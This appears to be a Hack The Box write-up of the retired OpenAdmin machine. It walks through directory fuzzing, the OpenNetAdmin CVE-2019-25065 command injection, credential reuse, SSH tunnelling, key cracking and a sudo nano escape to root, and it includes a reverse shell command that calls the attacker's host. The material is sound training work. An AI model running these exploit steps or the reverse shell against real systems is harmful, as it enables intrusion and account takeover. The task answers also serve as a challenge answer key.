@@ -1,0 +1,278 @@
+---
+title: "OpenAdmin"
+description: "HackTheBox OpenAdmin: ffuf finds exposed sites, OpenNetAdmin CVE-2019-25065 gives a www-data shell, a leaked config password unlocks SSH, and the internal vhost plus a cracked key lead to joanna, whose sudo nano access gives root."
+date: "2026-12-14"
+difficulty: "Easy"
+published: true
+---
+
+# OpenAdmin
+
+[Machine link](https://app.hackthebox.com/machines/OpenAdmin)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | OpenAdmin |
+| **Platform** | Hack The Box |
+| **Difficulty** | Easy |
+| **OS** | Linux (Ubuntu) |
+| **Release** | 2020-01-04, retired 2020-05-02 |
+| **Target** | 10.129.2.37 |
+| **Attack vector** | Directory fuzzing, OpenNetAdmin RCE (CVE-2019-25065), credential reuse, SSH port forwarding, `ssh2john` key cracking, sudo nano |
+
+## Summary
+
+OpenAdmin is an easy Linux machine that chains a leaked source archive into full root access. The Apache server hosts OpenNetAdmin 18.1.1 at `/ona/`. Exploiting its unauthenticated command injection (CVE-2019-25065) yields a shell as `www-data`, where `database_settings.inc.php` leaks a password reused by `jimmy` over SSH. On the host, an internal Apache virtual host runs as `joanna`; cracking jimmy's internal password and forwarding the port exposes joanna's encrypted SSH key. Cracking its passphrase grants user access, and `sudo /bin/nano /opt/priv` escalates to root via nano's execute shortcut.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -A 10.129.2.37
+```
+
+```text
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
+80/tcp open  http    Apache httpd 2.4.29 (Ubuntu)
+|_http-title: Apache2 Ubuntu Default Page: It works
+```
+
+Inputting the IP address into the browser shows the Apache2 default page. Fuzzing with `ffuf` then enumerates the directories on the web server.
+
+![Apache2 Ubuntu default page at the target IP](/images/writeups/hackthebox/openadmin-apache-default.png)
+
+### Task 1
+
+**There are three directories on the webserver. /artwork, sierra, and what else?**
+
+```bash
+ffuf -u http://10.129.2.37/FUZZ -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-small.txt
+```
+
+```text
+music                   [Status: 301]
+artwork                 [Status: 301]
+sierra                  [Status: 301]
+```
+
+I visited each of the three directories:
+
+![The artwork site](/images/writeups/hackthebox/openadmin-artwork.png)
+
+![The Sierra site](/images/writeups/hackthebox/openadmin-sierra.png)
+
+![The music site](/images/writeups/hackthebox/openadmin-music.png)
+
+**Answer:** `/music`
+
+### Task 2
+
+**On the page at /music, there is a link that doesn't point to another link on /music, but rather an administration tool. What is the relative path?**
+
+The login link directs to `http://10.129.2.37/ona/`.
+
+**Answer:** `/ona`
+
+The OpenNetAdmin dashboard lists `DNS Domains 1` under Record Counts, which provides the domain name for the IP address, `openadmin.htb`:
+
+![DNS Domain Administration showing openadmin.htb](/images/writeups/hackthebox/openadmin-dns-domain.png)
+
+```bash
+echo "10.129.2.37 openadmin.htb" | sudo tee -a /etc/hosts
+```
+
+### Task 3
+
+**What is the version number of OpenNetAdmin that runs on the remote machine?**
+
+![OpenNetAdmin dashboard showing version 18.1.1](/images/writeups/hackthebox/openadmin-ona.png)
+
+**Answer:** `18.1.1`
+
+### Task 4
+
+**If you exploit this instance to get code execution on the machine, in the context of what user is the execution happening?**
+
+I looked up `opennetadmin 18.1.1 cve` to get the CVE, then the [PoC](https://github.com/tr3m0x/CVE-2019-25065-poc/tree/main):
+
+```console
+$ python3 exploit.py exploit http://10.129.2.37/ona/ id
+[*] Target URL: http://10.129.2.37/ona/
+[*] Executing payload: id
+
+[+] Output:
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+$ python3 exploit.py exploit http://10.129.2.37/ona/ whoami
+www-data
+```
+
+I set up a listener and ran the reverse shell payload:
+
+```bash
+nc -lvnp 4444
+```
+
+```console
+$ python3 exploit.py exploit http://10.129.2.37/ona/ "bash -c 'bash -i >& /dev/tcp/10.10.14.177/4444 0>&1'"
+```
+
+The listener received the connection. For a fully interactive TTY shell:
+
+```console
+www-data@openadmin:/opt/ona/www$ script /dev/null -c bash
+```
+
+Look inside the application config. `database_settings.inc.php` leaks the database password, with the password value masked here:
+
+```console
+www-data@openadmin:/opt/ona/www$ cat local/config/database_settings.inc.php
+'db_login' => 'ona_sys',
+'db_passwd' => 'n1nj…ri0R!',
+'db_database' => 'ona_default',
+```
+
+**Answer:** `www-data`
+
+### Task 5
+
+We found the password for `jimmy` in the database settings file.
+
+**Answer:** `n1nj…ri0R!`
+
+### Task 6
+
+**What's the name of the virtual host running under user "joanna"?**
+
+SSH in as `jimmy` with the recovered password:
+
+```bash
+ssh jimmy@10.129.2.37
+```
+
+```text
+jimmy@openadmin:~$ id
+uid=1000(jimmy) gid=1000(jimmy) groups=1000(jimmy),1002(internal)
+```
+
+Jimmy is a member of the `internal` group, so enumerate the Apache site configuration:
+
+```console
+jimmy@openadmin:/etc/apache2/sites-enabled$ cat internal.conf
+Listen 127.0.0.1:52846
+
+<VirtualHost 127.0.0.1:52846>
+    ServerName internal.openadmin.htb
+    DocumentRoot /var/www/internal
+
+<IfModule mpm_itk_module>
+AssignUserID joanna joanna
+</IfModule>
+</VirtualHost>
+```
+
+**Answer:** `internal.openadmin.htb`
+
+### Task 7
+
+**What's the password for jimmy on the internal vhost?**
+
+The internal document root is `/var/www/internal`. Listing it shows `index.php`, whose login check compares the SHA-512 hash of the submitted password against a stored hash. I submitted that hash to CrackStation:
+
+![CrackStation recovering the SHA-512 hash](/images/writeups/hackthebox/openadmin-crackstation.png)
+
+**Answer:** `Reve…led`
+
+### Task 8
+
+**What's the password for Joanna's private key?**
+
+Add the internal hostname locally and forward the internal port over SSH so the site can be browsed:
+
+```bash
+echo "127.0.0.1 internal.openadmin.htb" | sudo tee -a /etc/hosts
+ssh -L 52846:127.0.0.1:52846 jimmy@10.129.2.37
+```
+
+![The restricted internal login page](/images/writeups/hackthebox/openadmin-internal-login.png)
+
+Logging in as `jimmy` displays an encrypted RSA private key and a hint not to forget the "ninja" password. Save the key, convert it with `ssh2john`, and crack the passphrase with `john` using rockyou:
+
+```bash
+chmod 600 id_rsa
+ssh2john id_rsa > id_rsa.hash
+john --wordlist=/usr/share/wordlists/rockyou.txt id_rsa.hash
+```
+
+```text
+blood…ninjas      (id_rsa)
+```
+
+**Answer:** `blood…ninjas`
+
+### Task 9: User Flag
+
+SSH in as `joanna` using the recovered key and passphrase:
+
+```bash
+ssh joanna@10.129.2.37 -i id_rsa
+```
+
+```console
+joanna@openadmin:~$ ls
+user.txt
+joanna@openadmin:~$ cat user.txt
+44a6…ab0a
+```
+
+### Task 10
+
+**What is the name of the binary (without path) that Joanna can run as root?**
+
+```bash
+sudo -l
+```
+
+```text
+User joanna may run the following commands on openadmin:
+    (ALL) NOPASSWD: /bin/nano /opt/priv
+```
+
+**Answer:** `nano`
+
+### Task 11: Root Flag
+
+Launch nano with sudo, press `Ctrl + R` to read a file, then `Ctrl + X` to execute a command and enter the payload `reset; sh 1>&0 2>&0`:
+
+```console
+$ sudo /bin/nano /opt/priv
+Command to execute: reset; sh 1>&0 2>&0
+# whoami
+root
+root@openadmin:~# cat root.txt
+250c…b214
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved OpenAdmin](/images/writeups/hackthebox/openadmin-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Hidden directories are still served.** Directory fuzzing exposed `/artwork`, `/sierra` and `/music`, and the music site linked to the `/ona` administration tool.
+- **Old web apps carry public exploits.** OpenNetAdmin 18.1.1 had a known unauthenticated command injection (CVE-2019-25065) that gave code execution as `www-data`.
+- **Config files leak reusable credentials.** The database password in `database_settings.inc.php` was also jimmy's SSH and sudo password.
+- **A localhost-only vhost is reachable through SSH forwarding.** The internal site bound to `127.0.0.1:52846` but ran as joanna under `mpm_itk`, so a tunnel plus the cracked internal password exposed her encrypted key.
+- **Editors with root privileges are shells.** `sudo /bin/nano /opt/priv` allowed executing arbitrary commands through nano's `Ctrl + X` shortcut.
